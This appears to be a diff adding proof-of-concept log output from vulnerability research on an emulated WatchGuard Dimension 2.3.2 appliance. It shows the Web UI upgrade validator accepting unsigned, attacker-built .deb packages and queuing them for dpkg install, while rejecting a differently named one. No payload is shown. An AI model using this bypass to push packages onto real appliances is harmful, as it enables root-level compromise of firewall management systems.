@@ -1,0 +1,41 @@
+### 0. emulated appliance
+uid=0(root) gid=0(root) groups=0(root)
+PRETTY_NAME="Ubuntu 20.04.5 LTS"
+Linux 5.4.0-216-generic x86_64
+cmdline: console=ttyS0 rdinit=/init panic=-1 loglevel=3
+[    0.000000] Hypervisor detected: KVM
+[    0.000000] kvm-clock: Using msrs 4b564d01 and 4b564d00
+model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
+Python 2.7.18
+4996a32c56b329349184aeefdc6b170ba3253d39abfee28685b7907e385ef19a  lib/python2.7/site-packages/wg_wsc/sys_info_api.pyc
+4b4e025d776bc55cf41de535a59a35637ef07d1a8e2afa08da5b8bfb2b55516a  bin/wg_system_task.pyc
+### 1. appliance state: the genuine package identity is registered in dpkg (models a factory Dimension 2.3.2)
+Preparing to unpack .../lsb-watchguard-dimension_2.3.2-752514_amd64.deb ...
+Unpacking lsb-watchguard-dimension (2.3.2-752514) ...
+Setting up lsb-watchguard-dimension (2.3.2-752514) ...
+lsb-watchguard-dimension 2.3.2-752514 install ok installed
+lsb-watchguard-dimension: /opt/watchguard/dimension
+### 2. Web UI 'System > Upgrade' upload stage (admin session): vendor validator on attacker-built .deb files
+[log line 22: CryptographyDeprecationWarning printed by the vendor pyOpenSSL egg, 282 chars, omitted here]
+
+--- uploaded file: /var/opt/watchguard/dimension/upload/upload.aaaa1.deb
+file(1)                    : /var/opt/watchguard/dimension/upload/upload.aaaa1.deb: Debian binary package (format 2.0), wi ...[clipped]
+dpkg_utils.get_package_type: 1
+    [webui log] Upgrade file info: lsb-watchguard-dimension	9.9.9-attacker	unsigned package built by the PoC (ls ...
+validate_upgrade_file      : None
+    [webui log] Writing data to /var/opt/watchguard/dimension/system/task-requests/dpkg-install.poc-uuid-aaaa1.j ...
+=> ACCEPTED, task request written: /var/opt/watchguard/dimension/system/task-requests/dpkg-install.poc-uuid-aaaa1.json
+{
+    "task-type": "dpkg-install", 
+    "task-data": {
+        "package-file": "/var/opt/watchguard/dimension/upload/upload.aaaa1.deb"
+    }
+}
+... (log lines 37-53: the 1.0.0-attacker package is accepted the same way) ...
+--- uploaded file: /var/opt/watchguard/dimension/upload/upload.aaaa3.deb
+file(1)                    : /var/opt/watchguard/dimension/upload/upload.aaaa3.deb: Debian binary package (format 2.0), wi ...[clipped]
+dpkg_utils.get_package_type: 1
+    [webui log] Upgrade file info: lsb-watchguard-other	9.9.9-attacker	unsigned package built by the PoC (lsb-wa ...
+validate_upgrade_file      : 'Incorrect .deb package file'
+=> REJECTED by the Web UI, upload deleted, no task created
+dpkg-install.poc-uuid-aaaa1.json  dpkg-install.poc-uuid-aaaa2.json
